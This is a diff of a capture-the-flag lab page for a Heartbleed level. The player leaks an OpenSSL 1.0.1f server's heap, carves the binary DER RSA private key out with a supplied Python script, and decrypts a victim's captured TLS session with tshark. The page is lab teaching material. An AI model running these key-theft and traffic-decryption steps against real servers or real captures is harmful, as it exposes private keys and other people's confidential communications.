@@ -1,48 +1,85 @@
-# Level 4 — Decrypt a captured TLS session with the stolen key
+# Level 4 — Carve the binary private key and decrypt a captured session
 
 **Category:** attack · **Points:** 400 · **Target:** `vulnerable` (OpenSSL 1.0.1f, port 4433)
 
 ## Scenario
-In level 2 you stole the server's TLS **private key** and shrugged — the portal
-re-encrypts its traffic on every connection, so what's one key worth? This is
-what it's worth. Someone kept a **packet capture** of a victim's encrypted
-session to the server. The session used RSA key exchange — no forward secrecy —
-so the very key you leaked is enough to **decrypt the whole conversation after
-the fact**. The victim's secret is sitting in that capture in plaintext, waiting
-for the key.
+The crown jewel is the server's **TLS private key**. This time it isn't sitting
+in memory as convenient text — it's there as **raw binary** (DER), the exact
+bytes OpenSSL holds a key in, NUL bytes and all. No `BEGIN PRIVATE KEY` banner to
+grep for; you have to recognise the key by its **structure** and carve it out of
+the over-read yourself.
+
+Why bother? Because someone kept a **packet capture** of a victim's encrypted
+session to the server. That session used RSA key exchange — **no forward
+secrecy** — so the very key you carve out decrypts the whole conversation after
+the fact. The victim's secret is sitting in that capture, waiting for the key.
 
 ## Your objective
-Leak the server's private key with Heartbleed (as in level 2), download the
-published capture `flag4.pcap`, and **decrypt it with the key** to read the
-victim's secret. The flag is inside the decrypted session.
+Leak the server's private key with Heartbleed, **carve the binary DER key** out
+of the raw memory, download the published capture `flag4.pcap`, and **decrypt it
+with the key** to read the victim's secret. The flag is inside the decrypted
+session.
 
 ## What you're given
 - `vulnerable` — OpenSSL 1.0.1f TLS server on `vulnerable:4433`. Its private key
-  is resident in heap memory (leak it with Heartbleed), and at boot it recorded
-  one victim session into `flag4.pcap`.
+  is resident in heap memory as binary DER (carve it out of the over-read), and
+  at boot it recorded one victim session into `flag4.pcap`.
 - `webapp` — the portal at <http://localhost:8090>; it serves the capture at
-  <http://localhost:8090/flag4.pcap>. The ciphertext is public — only the key
-  decrypts it.
-- `attacker` — the Heartbleed client (`heartbleedExploit.py`) **and** `tshark`,
-  ready to decrypt the capture.
+  <http://localhost:8090/flag4.pcap>. The capture is public — only the key
+  decrypts the session inside.
+- `attacker` — the Heartbleed client (`heartbleedExploit.py`), plus `python3`
+  (to carve the key) and `tshark` (to decrypt the capture). No host installs
+  needed.
 
 ## Approach
 > Assumes the lab is already up. If not, see [docs/how-to-run.md](../../docs/how-to-run.md).
 
-1. Leak the server's private key and carve it out — the same move as level 2 (raw
-   leak → find the one-line PEM → reverse the `~`/`_` encoding → verify).
-2. Download the published capture of the victim's session from the portal.
-3. Decrypt the capture with the stolen key and read the victim's HTTP request —
-   the flag is a query parameter in it. `tshark` is in the attacker image, or use
-   Wireshark's GUI.
+1. **Leak raw memory to a file.** `heartbleedExploit.py ... --raw > leak.bin`.
+   The key is in there as binary — it won't show up as readable text.
+2. **Carve the key by its DER structure.** An RSA key in DER starts with the
+   bytes `30 82 LL LL 02 01 00` (a SEQUENCE whose first element is `INTEGER 0`);
+   the two `LL` bytes are its length, so you know exactly where it ends. Pull
+   those bytes out and wrap them as a PEM file. (Hint 1 has a ready command.)
+3. **Download the capture** of the victim's session from the portal.
+4. **Decrypt the capture** with the carved key and read the victim's HTTP request
+   — the flag is a query parameter in it. `tshark` is in the attacker image.
 
 Stuck on the exact commands? Unfold the hints below.
 
 ## Hints
-<details><summary>Hint 1</summary>This level reuses level 2: get the server's private key first. Leak raw memory and carve the one-line PEM, reversing the <code>~</code>/<code>_</code> encoding — e.g. <code>... --raw > leak.bin</code> then <code>tr -c '[:print:]' '\n' &lt; leak.bin | grep -oE 'keypem=-----BEGIN_PRIVATE_KEY-----[^ ]*-----END_PRIVATE_KEY-----' | head -1 | sed 's/^keypem=//' | tr '~_' '\n ' > server.key</code>.</details>
-<details><summary>Hint 2</summary>The capture decrypts with the key <b>alone</b> because the session used RSA key exchange (cipher <code>TLS_RSA_WITH_AES_128_CBC_SHA</code>) — there is no forward secrecy to stop you.</details>
-<details><summary>Hint 3</summary>Download the capture (<code>curl -s http://localhost:8090/flag4.pcap -o flag4.pcap</code>), then decrypt it with the key using <code>tshark</code> from the attacker image — no host install needed. From the folder holding <code>flag4.pcap</code> and <code>server.key</code>: <code>docker compose run --rm -v "$PWD:/data" -w /data attacker tshark -r flag4.pcap -o 'uat:rsa_keys:"server.key",""' -d tcp.port==4434,tls -Y http.request -T fields -e http.request.uri</code>. Prefer a GUI? Open the pcap in Wireshark → <i>Preferences → Protocols → TLS → RSA keys list</i>, add <code>server.key</code>, then filter on <code>http</code>.</details>
-<details><summary>Hint 4</summary>The victim's secret is in the decrypted HTTP request line, as a query parameter: <code>corp_secret=CTF_FLAG{...}</code>.</details>
+<details><summary>Hint 1 — leak and carve the binary key</summary>
+Leak raw memory, then carve the DER key and wrap it as PEM. The carve is a few
+lines of Python (in the attacker image); run it against the leak with your folder
+mounted:
+<pre>
+# leak raw bytes to a file (re-run if the carve says "no key header")
+docker compose run --rm -T attacker python3 heartbleedExploit.py vulnerable --raw > leak.bin
+
+# carve the DER key out of the leak and write server.key (PEM)
+docker compose run --rm -T -v "$PWD:/data" -w /data attacker python3 - leak.bin server.key &lt;&lt;'PY'
+import base64, sys, textwrap
+leak = open(sys.argv[1], 'rb').read()
+i = 0
+while True:
+    j = leak.find(b'\x30\x82', i)
+    if j &lt; 0:
+        sys.exit('no DER key header in this leak — run the exploit again')
+    if leak[j+4:j+7] == b'\x02\x01\x00':          # 30 82 LL LL 02 01 00
+        n = leak[j+2] * 256 + leak[j+3]           # 2-byte DER length
+        der = leak[j:j+4+n]
+        b64 = '\n'.join(textwrap.wrap(base64.b64encode(der).decode(), 64))
+        open(sys.argv[2], 'w').write(
+            '-----BEGIN RSA PRIVATE KEY-----\n' + b64 + '\n-----END RSA PRIVATE KEY-----\n')
+        print('carved', len(der), 'bytes ->', sys.argv[2])
+        break
+    i = j + 1
+PY
+</pre>
+The key isn't in every over-read, so re-run the leak if the carve can't find it.
+</details>
+<details><summary>Hint 2 — why the key alone is enough</summary>The capture decrypts with the key <b>alone</b> because the session used RSA key exchange (cipher <code>TLS_RSA_WITH_AES_128_CBC_SHA</code>) — there is no forward secrecy to stop you.</details>
+<details><summary>Hint 3 — download and decrypt</summary>Download the capture (<code>curl -s http://localhost:8090/flag4.pcap -o flag4.pcap</code>), then decrypt with <code>tshark</code> from the attacker image. From the folder holding <code>flag4.pcap</code> and the carved <code>server.key</code>: <code>docker compose run --rm -v "$PWD:/data" -w /data attacker tshark -r flag4.pcap -o 'uat:rsa_keys:"server.key",""' -d tcp.port==4434,tls -Y http.request -T fields -e http.request.uri</code>. Prefer a GUI? Open the pcap in Wireshark → <i>Preferences → Protocols → TLS → RSA keys list</i>, add <code>server.key</code>, then filter on <code>http</code>.</details>
+<details><summary>Hint 4 — where the flag is</summary>The victim's secret is in the decrypted HTTP request line, as a query parameter: <code>corp_secret=CTF_FLAG{...}</code>.</details>
 
 ## Submitting
 ```bash
